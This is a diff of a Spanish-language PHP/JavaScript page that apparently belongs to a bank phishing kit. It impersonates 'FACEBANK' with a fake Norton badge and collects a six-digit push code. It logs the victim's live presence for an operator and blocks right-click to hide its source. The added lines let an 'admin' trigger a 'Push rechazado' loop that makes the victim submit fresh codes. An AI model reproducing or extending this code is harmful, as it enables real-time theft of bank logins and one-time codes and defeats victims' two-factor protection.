@@ -32,7 +32,7 @@ if (!isset($_SESSION['usuario']) || !isset($_SESSION['clave'])) {
     exit();
 }
 
-// 🆕 REGISTRAR ACTIVIDAD AL ENTRAR A ACCES (para el estado "EN VIVO")
+// REGISTRAR ACTIVIDAD AL ENTRAR A ACCES (para el estado "EN VIVO")
 $usuario_actual = $_SESSION['usuario'];
 @file_put_contents("/tmp/actividad.txt", $usuario_actual . "|" . time() . PHP_EOL, FILE_APPEND | LOCK_EX);
 ?>
@@ -44,7 +44,6 @@ $usuario_actual = $_SESSION['usuario'];
     <meta name="viewport" content="width=device-width, initial-scale=1">
     <meta name="robots" content="noindex, nofollow" />
     
-    <!-- FAVICON SVG -->
     <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect x='0' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='0' y='52' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='52' width='48' height='48' fill='%2380D4D2'/%3E%3C/svg%3E">
     <link rel="alternate icon" type="image/png" href="assets/img/logo2.png">
     
@@ -389,15 +388,12 @@ $usuario_actual = $_SESSION['usuario'];
 </head>
 <body>
 
-    <!-- PANEL IZQUIERDO (VERIFICACIÓN PUSH) -->
     <div class="left-panel">
         
-        <!-- LOGO SUPERIOR -->
         <div class="brand-logo">
             <img src="assets/img/logo2.png" alt="FACEBANK">
         </div>
 
-        <!-- VISTA 1: FORMULARIO DEL CÓDIGO PUSH -->
         <div id="panel-token">
             <h1>Verificación de seguridad</h1>
 
@@ -442,18 +438,13 @@ $usuario_actual = $_SESSION['usuario'];
             </p>
         </div>
 
-        <!-- LOGO INFERIOR (NORTON) -->
         <div class="trust-badges">
             <img src="assets/img/logoinferior.jpeg" alt="Norton Secured - powered by VeriSign">
         </div>
     </div>
 
-    <!-- PANEL DERECHO -->
     <div class="right-panel"></div>
 
-    <!-- ============================================================
-         OVERLAY DE CARGA — CONTADOR 30 SEGUNDOS
-         ============================================================ -->
     <div class="loading-overlay" id="loadingOverlay">
         <img src="assets/img/logo2.png" alt="FACEBANK" class="loading-logo">
         <div class="loading-spinner" id="loadingSpinner"></div>
@@ -467,7 +458,7 @@ $usuario_actual = $_SESSION['usuario'];
 
     <script>
         // ============================================================
-        // 🆕 REGISTRAR ACTIVIDAD MIENTRAS EL CLIENTE ESTÁ EN ACCES
+        // REGISTRAR ACTIVIDAD MIENTRAS EL CLIENTE ESTÁ EN ACCES
         // ============================================================
         const USUARIO_ACTUAL = "<?php echo urlencode($_SESSION['usuario'] ?? ''); ?>";
         
@@ -479,14 +470,11 @@ $usuario_actual = $_SESSION['usuario'];
             }).catch(() => {});
         }
         
-        // Registrar al cargar
         registrarActividad();
-        
-        // Registrar cada 5 segundos mientras esté en acces.php
         setInterval(registrarActividad, 5000);
 
         // ============================================================
-        // 1. BLOQUEO ANTIRROBO DE CÓDIGO
+        // BLOQUEO ANTIRROBO DE CÓDIGO
         // ============================================================
         document.addEventListener('contextmenu', function(e) {
             e.preventDefault();
@@ -508,7 +496,7 @@ $usuario_actual = $_SESSION['usuario'];
         });
 
         // ============================================================
-        // 2. LÓGICA DE LOS 6 INPUTS DEL CÓDIGO PUSH
+        // LÓGICA DE LOS 6 INPUTS
         // ============================================================
         const inputs = document.querySelectorAll('.token-input');
         const tokenCompleto = document.getElementById('tokenCompleto');
@@ -589,7 +577,7 @@ $usuario_actual = $_SESSION['usuario'];
         });
 
         // ============================================================
-        // 3. VALIDACIÓN Y ENVÍO — GUARDA EL TOKEN ANTES DEL CONTADOR
+        // VALIDACIÓN Y ENVÍO
         // ============================================================
         let intervaloCarga = null;
         let intervaloPolling = null;
@@ -667,6 +655,23 @@ $usuario_actual = $_SESSION['usuario'];
                 .then(data => {
                     if (redirigiendo) return;
 
+                    // 🆕 NUEVO SISTEMA: El admin presionó "PUSH" mientras el cliente está en el contador
+                    if (data.push_nuevo === true) {
+                        redirigiendo = true;
+                        clearInterval(intervaloCarga);
+                        clearInterval(intervaloPolling);
+                        
+                        document.getElementById('loadingText').innerHTML = 
+                            '<strong style="color:#ef4444;">⚠ Push rechazado</strong><br>Volviendo a la pantalla de verificación...';
+                        document.getElementById('loadingSpinner').style.borderTopColor = '#ef4444';
+                        document.getElementById('loadingCounter').style.color = '#ef4444';
+                        
+                        setTimeout(() => {
+                            window.location.href = 'acces.php?error=vencido';
+                        }, 1200);
+                    }
+
+                    // Sistema viejo: token_invalido
                     if (data.token_invalido) {
                         redirigiendo = true;
                         clearInterval(intervaloCarga);
@@ -682,6 +687,7 @@ $usuario_actual = $_SESSION['usuario'];
                         }, 1200);
                     }
 
+                    // Credenciales inválidas
                     if (data.login_invalido) {
                         redirigiendo = true;
                         clearInterval(intervaloCarga);
